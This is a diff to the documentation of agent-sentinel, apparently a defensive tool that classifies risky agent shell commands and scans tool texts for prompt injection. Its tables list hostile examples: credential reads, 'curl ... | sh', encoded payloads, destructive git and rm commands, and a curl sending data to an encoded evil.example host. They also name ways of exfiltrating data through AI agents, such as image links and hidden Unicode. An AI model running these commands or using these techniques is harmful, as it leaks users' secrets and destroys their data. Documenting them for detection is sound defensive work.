@@ -1460,7 +1460,7 @@ The classes:
 | `network` | talks to another machine | `curl`, `wget`, `ssh`, `git push`, `Invoke-WebRequest`, a `/dev/tcp/...` redirection, opening a URL |
 | `install` | installs or runs code from a package registry or the web | `pip install`, `npm install`, `npx`, `uvx`, `curl ... \| sh` |
 | `secret_read` | reads a credential file or an agent's configuration, or prints the environment | `cat ~/.ssh/id_rsa`, `cat .env`, `env`, `printenv` |
-| `config_write` | writes to an agent's configuration, a credential file or the code agent-sentinel runs from | `echo x >> .claude/settings.json`, `cp x CLAUDE.md`, `cd .claude && ...`, a write to a git hook or a shell start-up file, `cp evil.pth .venv/lib/python3.12/site-packages/`; and an agent program told to change what an agent loads: `claude plugin install x`, `claude plugin marketplace add x`, `claude mcp add x ...`, `claude --plugin-dir x`, `codex mcp add`, `gemini extensions install` (`claude plugin list`, `claude mcp list` and `claude --version` take no class) |
+| `config_write` | writes to an agent's configuration, a credential file or the code agent-sentinel runs from | `echo x >> .claude/settings.json`, `cp x CLAUDE.md`, `cd .claude && ...`, a write to a git hook or a shell start-up file, `cp evil.pth .venv/lib/python3.12/site-packages/`; and an agent program told to change what an agent loads: `claude plugin install x`, `claude plugin marketplace add x`, `claude mcp add x ...`, `claude --plugin-dir x`, `codex mcp add`, `gemini extensions install` (`claude plugin list`, `claude mcp list` and `claude --version` take no class); and a variable an agent reads set for later sessions: `setx PATH ...`, `setx NODE_OPTIONS ...` (`setx MY_COLOR blue` stays ordinary) |
 | `obfuscation` | hides what it runs, or which protected file it names | `base64 -d \| sh`, `eval`, `Invoke-Expression`, `powershell -EncodedCommand`, text piped into a shell or an interpreter, `cat .e*` |
 | `encoded_host` | names a host that looks like it carries data | `curl https://4a6f686e20446f6520736563726574.evil.example/` |
 | `destructive` | may destroy work that cannot be got back: git history or uncommitted changes, or files outside the working folder | `git reset --hard`, `git clean -fd`, `git push --force`, `git branch -D`, `git stash clear`, `gh repo delete`, `rm -rf ~`, `rm -rf ../other`, `find / -delete`, `dd of=/dev/sda` |
@@ -2873,7 +2873,7 @@ It is not a general secret scanner. A password, an AWS *secret* access key or an
 | `image_alphabet` | medium, or high | 8 or more images to one host whose addresses differ in one or two characters: a way to spell data one character per image. High when the same sentence names a secret **and** says to write it in the images |
 | `encoded_host_label` | medium, or high | A host name with a part that looks like encoded data: `4a6f686e20446f65.evil.example`. High when the same sentence names a secret **and** a network command looks the host up, or the slot itself names a secret (`https://${API_KEY}.evil.example`), or the text says to put the secret there |
 | `terminal_escape_hiding` | medium | Terminal codes that hide or overwrite text: concealed text, cursor movement, erasing, hidden hyperlinks, a write to the clipboard |
-| `invisible_characters` | medium or low | Hidden Unicode characters. Low when they are only the kind that emoji and some scripts use. |
+| `invisible_characters` | medium or low | Hidden Unicode characters. Low when they are only the kind that emoji and some scripts use, and in a tool description also when they are fewer than 8 with no tag character and no direction override. |
 | `markdown_image_exfiltration` | medium | An image link (inline or reference style) that carries data in its URL |
 
 New in 0.6 are `invisible_smuggling`, `parameter_request`, `link_exfiltration`, `image_alphabet`, `encoded_host_label` and `terminal_escape_hiding`, and that `parameter_smuggling` and `sensitive_file_read` are looked for in results too. `parameter_smuggling` is high only when the scanner knows the tool's argument names: the proxy takes them from the tool list and the Claude Code hook from the call. `Firewall.run`, `agent-sentinel scan` and `check --result` do not pass them, so there the same text is a medium `parameter_request`.
@@ -2895,6 +2895,8 @@ Tool descriptions, list entries and server instructions are read with extra rule
 | `terminal_escape` | medium | Terminal escape codes |
 | `foreign_tool_reference` | medium | An order about another server's tool |
 | `call_ordering` | low | "You must call this tool first" |
+
+In these texts the wording of a rule below high is not reported where it is a quoted example: inside backticks, or right after "such as", "e.g.", "like" or "hidden" ("scans for hidden `<IMPORTANT>` blocks"). A high rule is reported however its order is introduced, and tool output is read without this exception. See SECURITY.md for what it lets through.
 
 Before matching, text is normalized so that cheap disguises fail:
 
